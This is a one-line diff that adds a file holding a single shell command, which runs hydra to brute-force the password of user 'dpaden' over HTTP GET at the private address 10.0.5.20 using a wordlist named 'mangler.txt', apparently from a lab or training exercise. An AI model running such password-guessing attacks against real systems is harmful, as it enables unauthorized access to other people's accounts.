@@ -1,0 +1,1 @@
+sudo hydra -l dpaden -P mangler.txt http-get://10.0.5.20
